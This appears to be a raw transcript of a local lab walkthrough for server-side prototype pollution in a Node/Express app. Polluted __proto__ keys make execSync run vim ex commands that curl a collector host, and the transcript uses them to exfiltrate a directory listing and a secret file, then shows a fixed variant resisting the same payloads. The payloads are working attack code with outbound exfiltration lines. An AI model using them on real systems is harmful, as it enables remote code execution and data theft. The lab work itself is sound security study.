@@ -1,0 +1,86 @@
+Exfiltrating sensitive data via server-side prototype pollution — raw transcript (local lab, verified)
+
+  lab :4800 (vulnerable)  lab-secure :4801 (fixed)  collector :4802 (OOB stand-in, host side)
+
+--- STEP 1: login (admin already granted) ---
+POST /login
+username=wiener&password=peter
+-> 303 See Other, Set-Cookie: session=<32-hex>
+-> GET / 200 (logged in as wiener; this lab hands you escalated privileges)
+
+--- STEP 2: the maintenance jobs form ---
+GET /admin
+-> 200 — "Maintenance jobs" form: checkboxes db-cleanup / fs-cleanup,
+   hidden csrf=<16-hex> + sessionId=<32-hex> (posted as JSON to /admin/jobs)
+
+--- STEP 3: prototype pollution source + "json spaces" detection ---
+POST /my-account/change-address   (raw JSON body, sent byte-for-byte like Burp)
+{"address_line_1":"X","__proto__":{"json spaces":10}}
+-> 200 — response JSON indented with 10 spaces (pollution confirmed):
+{
+          "username": "wiener",
+          "firstname": "Peter",
+          "lastname": "Wiener",
+          "address_line_1": "X",
+          ...
+          "isAdmin": true
+}
+(express' res.json() stringifies with app.get('json spaces'), which now
+ inherits 10 from the polluted Object.prototype)
+
+--- STEP 4: baseline jobs ---
+POST /admin/jobs
+{"csrf":"<16-hex>","sessionId":"<32-hex>","tasks":["db-cleanup","fs-cleanup"]}
+-> 200 {"results":[
+          {"description":"Database cleanup","name":"db-cleanup","success":true},
+          {"description":"Filesystem cleanup","name":"fs-cleanup","success":true}]}
+(clean run: execSync('node /app/jobs/<task>.js', { cwd: '/home/carlos' }) exits 0)
+
+--- STEP 5: RCE probe via the execSync shell/input gadget (Collaborator step, locally) ---
+POST /my-account/change-address
+{"address_line_1":"X","__proto__":{"shell":"vim","input":":! curl -d vim-rce-confirmed http://collector:8888/vim-probe\n"}}
+POST /admin/jobs   (same body as step 4)
+-> 200 {"results":[
+          {"description":"Database cleanup","name":"db-cleanup","success":false},
+          {"description":"Filesystem cleanup","name":"fs-cleanup","success":false}]}
+   (the jobs "fail": vim replaces /bin/sh, runs the ex command from the
+    polluted `input`, then exits with status 1 so execSync throws — exactly
+    like the real lab, where failed jobs still produce a Collaborator hit)
+collector logs (http://localhost:4802/logs):
+[{"time":"2026-10-17T14:48:27.035Z","method":"POST","path":"/vim-probe","body":"vim-rce-confirmed"},
+ {"time":"2026-10-17T14:48:29.081Z","method":"POST","path":"/vim-probe","body":"vim-rce-confirmed"}]
+   2 identical hits — the two maintenance jobs each run the polluted execSync
+
+--- STEP 6: exfiltrate the /home/carlos directory listing ---
+POST /my-account/change-address
+{"address_line_1":"X","__proto__":{"shell":"vim","input":":! ls -lah | base64 | curl -d @- http://collector:8888/ls\n"}}
+POST /admin/jobs -> results both success:false (as above)
+collector logs — 2 x POST /ls, body (base64):
+dG90YWwgMTJLCmRyd3hyLXhyLXggMiByb290IHJvb3QgNC4wSyBPY3QgMTcgMTQ6NDggLgpkcnd4ci14ci14IDEgcm9vdCByb290IDQuMEsgT2N0IDE3IDE0OjQ4IC4uCi1ydy1yLS1yLS0gMSByb290IHJvb3QgICAyOSBPY3QgMTcgMTQ6NDggc2VjcmV0Cg==
+-> decoded:
+total 12K
+drwxr-xr-x 2 root root 4.0K Oct 17 14:48 .
+drwxr-xr-x 1 root root 4.0K Oct 17 14:48 ..
+-rw-r--r-- 1 root root   29 Oct 17 14:48 secret
+
+--- STEP 7: exfiltrate the secret file ---
+POST /my-account/change-address
+{"address_line_1":"X","__proto__":{"shell":"vim","input":":! cat secret | base64 | curl -d @- http://collector:8888/secret\n"}}
+POST /admin/jobs -> results both success:false
+collector logs — 2 x POST /secret, body (base64):
+czNjcjN0LXY0bHUzLTlkOGY0YzJiMWE3ZTZkNWY=
+-> decoded: s3cr3t-v4lu3-9d8f4c2b1a7e6d5f
+
+--- STEP 8: submit the secret ---
+POST /submit-solution
+answer=s3cr3t-v4lu3-9d8f4c2b1a7e6d5f
+-> 303 See Other -> GET /
+-> banner: "Solved - congratulations!"
+
+--- STEP 9: secure variant (port 4801) — same payloads, immune ---
+POST /my-account/change-address {"address_line_1":"X","__proto__":{"json spaces":10}}
+-> 200 compact JSON (NOT indented — the allowlist merge never touches __proto__)
+POST /my-account/change-address {"address_line_1":"X","__proto__":{"shell":"vim","input":":! curl -d vim-rce-confirmed http://collector:8888/vim-probe\n"}}
+POST /admin/jobs -> {"results":[... db-cleanup success:true ... fs-cleanup success:true]}
+collector logs: 0 new hits (Object.prototype was never polluted, so the
+execSync options resolve shell/input to undefined and the jobs run normally)
